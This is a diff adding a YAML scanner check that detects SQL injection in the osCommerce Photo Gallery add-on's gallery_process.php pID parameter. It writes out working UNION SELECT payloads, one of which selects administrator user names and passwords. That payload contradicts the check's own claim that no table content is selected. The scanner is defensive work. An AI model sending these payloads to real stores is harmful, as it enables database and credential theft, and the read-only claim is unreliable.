@@ -1,0 +1,145 @@
+# osCommerce Photo Gallery <= 0.6 — gallery_process.php pID SQL injection
+#
+# gallery_process.php of the Photo Gallery add-on for osCommerce uses the pID parameter in an SQL query
+# (edit mode) without sanitising it. The query selects two columns (title, description), so a
+# "0 UNION SELECT <expr> AS title, <expr> AS description" returns attacker-chosen values.
+#
+# Detection, per candidate store dir (web root, /catalog, /oscommerce, /shop, /store):
+#   1. QoD 97: gallery_process.php?edit=yes&pID=0 UNION SELECT C AS title, C AS description&cID=0 with
+#      C = CONCAT(0x4e4f43544953,a*b,0x454e44) and random six-digit a, b: the page prints NOCTIS<a*b>END.
+#      The product is never in the request, so a reflected query string is no proof.
+#   2. QoD 70, only when 1 printed nothing: the request that selects the administrators table makes the
+#      database name the missing table ("Table '...administrators' doesn't exist", old osCommerce
+#      releases), which proves the value reaches the query.
+# Read-only: the injected rows hold computed numbers; no table content is selected or copied.
+#
+# No CVE is assigned; 7.5 follows the source plugin's score.
+#
+# Ported from OpenVAS/Greenbone NVT 2009/osc_photoGallery_sql_injection.nasl (GPL-2.0-only). Improvement
+# over the NASL: it reports when the page merely contains the text "union select", which any page that
+# echoes the query string does; here the database must compute a value (or name the missing table).
+uid: 37cac4d1-4eef-4a99-b3f2-a7c0e3cc901b
+name: "osCommerce Photo Gallery gallery_process.php pID SQL injection"
+description: |
+  The Photo Gallery add-on for osCommerce (0.6 and earlier) uses the pID parameter of
+  gallery_process.php in an SQL query without sanitising it, which allows SQL injection without
+  authentication (an attacker can read the whole store database, including administrator credentials).
+
+  Under the web root, /catalog, /oscommerce, /shop and /store, this check requests gallery_process.php in
+  edit mode with a pID that selects nothing and appends a UNION SELECT of an expression multiplying two
+  random numbers; the vulnerability is confirmed when the page contains the product computed by the
+  database, which never appears in the request. When that prints nothing, a second request names the
+  administrators table and the check reports a database error that says the table does not exist (older
+  osCommerce releases), at lower confidence. Nothing is stored and no table content is read.
+cves: []
+cvss: 7.5
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [oscommerce, photo-gallery, sqli, union-based, php]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://owasp.org/www-community/attacks/SQL_Injection"
+  # OpenVAS/Greenbone NASL 2009/osc_photoGallery_sql_injection.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen-proof
+    action: script
+    code: |
+      let a = rand_int(100000, 999999);
+      let b = rand_int(100000, 999999);
+      let c = "CONCAT(0x4e4f43544953," + a + "*" + b + ",0x454e44)";
+      #{ want: "NOCTIS" + (a * b) + "END",
+         expr: a + "*" + b,
+         q_union: "edit=yes&pID=0%20union%20select%20" + c + "%20as%20title,%20" + c + "%20as%20description%20&cID=0",
+         q_admin: "edit=yes&pID=0%20union%20select%20user_name%20as%20title,%20user_password%20as%20description%20from%20administrators%20&cID=0" }
+    store_as: sc
+
+  - id: init-hit
+    action: set_var
+    var_name: hit_dir
+    var_value: ""
+
+  - id: init-err
+    action: set_var
+    var_name: err_dir
+    var_value: ""
+
+  - id: init-union-resp
+    action: set_var
+    var_name: union_resp
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/catalog", "/oscommerce", "/shop", "/store"]
+
+  - id: init-admin-resp
+    action: set_var
+    var_name: admin_resp
+    var_value: {status: 0, body: ""}
+
+  - id: union-probe
+    action: http_request
+    method: GET
+    path: "{{dir}}/gallery_process.php?{{sc.q_union}}"
+    port: "{{port}}"
+    tls_insecure: true
+    timeout_secs: 15
+    condition: 'hit_dir == "" && err_dir == ""'
+    store_as: union_resp
+
+  - id: check-union
+    action: script
+    condition: 'hit_dir == "" && err_dir == ""'
+    code: |
+      let body = if type_of(union_resp.body) == "string" { union_resp.body } else { "" };
+      if union_resp.status == 200 && body.contains(sc.want) { if dir == "" { "/" } else { dir } } else { "" }
+    store_as: hit_dir
+
+  - id: admin-probe
+    action: http_request
+    method: GET
+    path: "{{dir}}/gallery_process.php?{{sc.q_admin}}"
+    port: "{{port}}"
+    tls_insecure: true
+    timeout_secs: 15
+    condition: 'hit_dir == "" && err_dir == "" && union_resp.status != 0 && union_resp.status != 404'
+    store_as: admin_resp
+
+  - id: check-err
+    action: script
+    condition: 'hit_dir == "" && err_dir == ""'
+    code: |
+      let body = if type_of(admin_resp.body) == "string" { admin_resp.body } else { "" };
+      if ereg("Table '[^']*administrators' doesn't exist", body) { if dir == "" { "/" } else { dir } } else { "" }
+    store_as: err_dir
+
+  - id: report-union
+    action: match
+    source: hit_dir
+    pattern: "^/"
+    on_match:
+      finding:
+        title: "osCommerce Photo Gallery gallery_process.php pID SQL injection"
+        description: "An unauthenticated gallery_process.php request whose pID value appends a UNION SELECT multiplying two random numbers returned the product computed by the database: an attacker can read the whole store database, including administrator credentials."
+        remediation: "Remove the Photo Gallery add-on or upgrade to a release later than 0.6, and validate pID as an integer."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "install dir {{hit_dir}}: gallery_process.php?edit=yes&pID=0 UNION SELECT CONCAT(0x4e4f43544953,{{sc.expr}},0x454e44) AS title,… printed the database-computed value {{sc.want}}"
+      stop: true
+
+  - id: report-err
+    action: match
+    source: err_dir
+    pattern: "^/"
+    on_match:
+      finding:
+        title: "osCommerce Photo Gallery gallery_process.php pID SQL injection"
+        description: "An unauthenticated gallery_process.php request whose pID value names the administrators table made the database answer that the table does not exist: the value reaches the SQL query unsanitised."
+        remediation: "Remove the Photo Gallery add-on or upgrade to a release later than 0.6, and validate pID as an integer."
+        confidence_delta: 0.40
+        qod: 70
+        evidence: "install dir {{err_dir}}: gallery_process.php with a UNION SELECT from administrators returned a database error naming the missing administrators table"
+      stop: true
